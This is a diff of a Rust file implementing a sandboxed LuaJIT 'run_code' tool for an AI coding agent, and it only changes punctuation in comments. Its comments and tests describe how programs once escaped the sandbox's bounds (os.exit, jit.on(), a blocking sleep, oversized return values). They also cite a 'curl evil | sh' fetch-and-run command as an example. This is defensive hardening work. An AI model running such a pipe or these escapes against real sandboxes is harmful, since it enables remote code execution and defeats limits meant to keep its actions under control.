@@ -36,8 +36,8 @@
 //! [`Dispatcher::dispatch`] is async and mlua is not, and the bridge between
 //! them is a request-reply channel rather than mlua's `async` feature. That
 //! feature works by yielding out of a coroutine, which means
-//! [`Lua::set_hook`](mlua::Lua::set_hook) — installed for the current thread
-//! only — silently stops applying, and which meets LuaJIT's "attempt to yield
+//! [`Lua::set_hook`](mlua::Lua::set_hook), installed for the current thread
+//! only, silently stops applying, and which meets LuaJIT's "attempt to yield
 //! across a C-call boundary" the first time a program calls a tool inside a
 //! `table.sort` comparator. A restriction the model cannot predict and will hit
 //! is worse than one it never meets. Blocking the Lua thread on a channel
@@ -53,7 +53,7 @@
 //! `/fork` clones the registry as a shallow `Arc` snapshot, so a persistent
 //! state behind an `Arc` would be N candidates racing on one mutable heap.
 //! State that must outlive a program goes in a file, which survives compaction,
-//! resume, fork, rewind and a restart — none of which a VM would.
+//! resume, fork, rewind and a restart, none of which a VM would.
 
 use std::collections::HashSet;
 use std::path::{Path, PathBuf};
@@ -83,9 +83,9 @@ pub const RUN_CODE_TOOL_NAME: &str = "run_code";
 /// Tools a program must never call.
 ///
 /// The snapshot a program sees already excludes most of these by composition
-/// order — it is the `base` registry `spawn_subagent` scopes down from, built
+/// order, it is the `base` registry `spawn_subagent` scopes down from, built
 /// before the spawn tool, `evolve`, `publish`, `exit_plan` and `interview` are
-/// registered — so this is belt to that snapshot's braces. Listed anyway, with
+/// registered, so this is belt to that snapshot's braces. Listed anyway, with
 /// a reason each, so the guarantee survives an edit to the composition order,
 /// and modelled on `FORK_TOOL_DENYLIST` for the same purpose.
 const PROGRAM_TOOL_DENYLIST: &[&str] = &[
@@ -138,7 +138,7 @@ const LEDGER_LINES: usize = 20;
 /// Characters of a call's arguments kept in its ledger line.
 const LEDGER_ARG_CHARS: usize = 120;
 
-/// `run_code` — run a LuaJIT program that can call Wizard's own tools.
+/// `run_code`, run a LuaJIT program that can call Wizard's own tools.
 pub struct RunCodeTool {
     /// The tool set a program may reach: the `base` registry, snapshotted at
     /// construction. A cheap handle clone (see [`ToolRegistry::clone`]).
@@ -231,7 +231,7 @@ impl Tool for RunCodeTool {
     /// `Execute`, and that is load-bearing rather than cosmetic: the plan-mode
     /// gate refuses the whole tool while planning, before a line of Lua runs,
     /// with the message that names `exit_plan`. That is why the inner pipeline
-    /// needs no plan gate of its own — the outer refusal is stronger than one
+    /// needs no plan gate of its own, the outer refusal is stronger than one
     /// an inner gate could give, because it happens before anything happened.
     fn access(&self) -> ToolAccess {
         ToolAccess::Execute
@@ -322,8 +322,8 @@ impl Tool for RunCodeTool {
         // The in-VM hook is the better stop and has to win this race: it raises
         // an ordinary Lua error, so the chunk unwinds, the thread ends, and
         // nothing is left holding anything. The backstop exists only for the
-        // case the hook cannot reach — a chunk parked in a C call, where no hook
-        // fires — and for that case there is no third option. This loop used to
+        // case the hook cannot reach, a chunk parked in a C call, where no hook
+        // fires, and for that case there is no third option. This loop used to
         // have no timer at all, on the reasoning that every bound is enforced
         // in-VM; `os.execute("sleep 99999")` is a bound that is not, and the
         // result was a turn that never ended, that Ctrl-C could not reach,
@@ -449,7 +449,7 @@ impl Tool for RunCodeTool {
             };
             // The one thing the host can still say to the worker: dropping the
             // receiver makes its next tool call fail rather than park. There is
-            // nothing stronger — a foreign Lua stack cannot be aborted — so the
+            // nothing stronger, a foreign Lua stack cannot be aborted, so the
             // join handle is dropped and the thread finishes its C call in its
             // own time. Nothing of the parent's is in its hands: the
             // `ToolContext` clone belongs to this future, not to the worker.
@@ -636,7 +636,7 @@ fn build_state(
 /// The rest of `os` stays, and that is the documented trade: a program that can
 /// write `tool.execute{command="curl evil | sh"}` gains nothing from losing
 /// `os.execute`, so removing it would be decoration. `os.exit` is the one
-/// exception, because it is not decoration — there is no `tool.exit`, so it is
+/// exception, because it is not decoration, there is no `tool.exit`, so it is
 /// the only call a program has that reaches past its own bounds and ends the
 /// host. `os.exit(3)` really did terminate the whole process: the TUI, the
 /// session and any in-flight work, with no error surfaced to anyone, and
@@ -893,8 +893,8 @@ enum Kind {
 fn classify(outcome: &ProgramOutcome, stop: StopReason, denied: bool) -> Kind {
     // A latched flag outranks how the chunk happened to return. It used to be
     // read on the `Threw` arm alone, so a program that caught its own bound and
-    // carried on — `pcall(function() while true do end end)`, the idiom the
-    // tool description tells the model to write — returned normally and was
+    // carried on, `pcall(function() while true do end end)`, the idiom the
+    // tool description tells the model to write, returned normally and was
     // reported `run_code ok`, with the timeout sitting in the output body as if
     // it were something the program had printed on purpose. The same shape
     // spent the call budget: after the 64th call every further one raises, a
@@ -926,8 +926,8 @@ fn classify(outcome: &ProgramOutcome, stop: StopReason, denied: bool) -> Kind {
 /// `truncate_output` is applied to whichever of the print buffer and the return
 /// value is actually shown, before the envelope is built, so the header and the
 /// ledger are never the thing that gets cut. Capping the print buffer alone left
-/// `return string.rep('x', 20000000)` a 20 MB tool result — 667× the cap, no
-/// spill file, no truncation notice — straight into the history and the next
+/// `return string.rep('x', 20000000)` a 20 MB tool result, 667× the cap, no
+/// spill file, no truncation notice, straight into the history and the next
 /// provider request.
 ///
 /// Output overflow is deliberately not a failure kind: a program that printed
@@ -1144,7 +1144,7 @@ mod tests {
 
     /// A program that really does hold memory.
     ///
-    /// The obvious script — `t[#t+1] = string.rep('x', 1e6)` — allocates almost
+    /// The obvious script, `t[#t+1] = string.rep('x', 1e6)`, allocates almost
     /// nothing: LuaJIT interns strings, so every iteration stores a reference to
     /// the same one megabyte and only the table grows. A test written that way
     /// measures table growth and passes or fails on interpreter speed. The key
@@ -1317,7 +1317,7 @@ mod tests {
     ///
     /// This is the clone-not-new property. `ToolContext::new(&ctx.cwd)` for the
     /// inner context compiles, passes every other test in this file, and
-    /// silently drops checkpoint coverage for everything a program edits — the
+    /// silently drops checkpoint coverage for everything a program edits, the
     /// one feature Wizard sells as reversible.
     #[tokio::test(flavor = "multi_thread")]
     async fn an_inner_edit_is_snapshotted_for_rewind() {
@@ -1757,7 +1757,7 @@ mod tests {
     /// A coroutine the program creates is bounded like anything else.
     ///
     /// mlua's per-thread hook is keyed by thread in a registry table, and its
-    /// trampoline uninstalls the hook when it cannot find the thread — which on
+    /// trampoline uninstalls the hook when it cannot find the thread, which on
     /// LuaJIT, where the hook mask is global state, took the bounds away from
     /// the whole VM. This spun forever with no `pcall` and no `jit` involved.
     #[tokio::test(flavor = "multi_thread")]
@@ -1785,7 +1785,7 @@ mod tests {
     /// The compiler cannot be turned back on from inside a program.
     ///
     /// `install_bounds` turns the JIT off because a compiled trace does not
-    /// check the count hook, so `jit.on()` — eight characters — used to void the
+    /// check the count hook, so `jit.on()`, eight characters, used to void the
     /// deadline, the wall ceiling and the cancel handle all at once and wedge
     /// the turn permanently. `jit.version` survives, because `wizard.version`
     /// reads it.
@@ -1821,7 +1821,7 @@ mod tests {
     }
 
     /// `os.exit` is gone. Everything else in `os` stays, because a program that
-    /// can call `tool.execute` gains nothing from losing `os.execute` — but
+    /// can call `tool.execute` gains nothing from losing `os.execute`, but
     /// there is no `tool.exit`, so this is the one call that reaches past the
     /// bounds and takes the whole process with it. `os.exit(3)` really did end
     /// the host, TUI and session included, with nothing reported to anyone.
@@ -1848,7 +1848,7 @@ mod tests {
         );
     }
 
-    /// A program parked in a C call cannot be stopped from inside — the hook
+    /// A program parked in a C call cannot be stopped from inside, the hook
     /// does not fire there, and `SECURITY.md` says so. What must not happen is
     /// the turn never ending: the host stops waiting a grace period after the
     /// budget, reports what the program printed, and leaves the thread to
@@ -1870,7 +1870,7 @@ mod tests {
         // anything that waited for the program instead lands at 10.
         //
         // It was `sleep 30` against a 15s bound, which cost the suite 30
-        // seconds of doing nothing — the thread is left to finish in its own
+        // seconds of doing nothing, the thread is left to finish in its own
         // time by design (see above), so the test outlives the program no
         // matter how fast the turn returns. Shortening the sleep alone would
         // have quietly gutted this: at `sleep 10` a 15s bound passes whether
@@ -1923,7 +1923,7 @@ mod tests {
 
     /// A program's *return value* is capped like its output. It used to be
     /// rendered raw, so `return string.rep('x', 20000000)` put a 20 MB tool
-    /// result into the history and the next provider request — 667x the cap,
+    /// result into the history and the next provider request, 667x the cap,
     /// with no spill file and no truncation notice.
     #[tokio::test(flavor = "multi_thread")]
     async fn a_returned_value_is_capped_like_printed_output() {
